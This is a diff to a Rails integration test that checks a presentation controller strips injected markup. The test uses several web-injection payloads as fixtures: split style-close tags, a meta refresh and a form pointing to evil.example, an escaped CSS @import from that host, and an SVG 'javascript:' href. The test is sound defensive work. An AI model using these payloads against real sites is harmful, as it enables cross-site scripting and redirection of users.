@@ -94,14 +94,17 @@ class PresentationsControllerTest < ActionDispatch::IntegrationTest
   test "prevents split style-close sequences in CSS from injecting HTML elements" do
     presentation = presentations(:safesky)
     en = presentation.translation_for(:en)
-    presentation.update!(css: %(</sty</stylele><meta http-equiv="refresh" content="0;url=https://evil.example">))
-    en.update!(body: %(<section class="slide"><style></sty</stylele><form action="https://evil.example"></form></style><h1>Safe</h1></section>))
+    presentation.update!(css: %(</sty</stylele><meta http-equiv="refresh" content="0;url=https://evil.example"> @\\69 mport url("https://evil.example/a.css");))
+    en.update!(body: %(<section class="slide" data-controller="journal"><style></sty</stylele><form action="https://evil.example"></form></style><svg><a href="#"><animate attributeName="href" to="javascript:alert(1)" /></a></svg><h1>Safe</h1></section>))
 
     get presentation_path(slug: en.slug, key: presentation.token)
 
     assert_response :success
     assert_select "meta[http-equiv=refresh]", count: 0
     assert_select "form", count: 0
+    assert_select "animate", count: 0
+    assert_select ".deck-stage [data-controller]", count: 0
+    assert_not_includes response.body, "evil.example/a.css"
     assert_select ".deck-stage > section.slide h1", text: "Safe"
   end
 
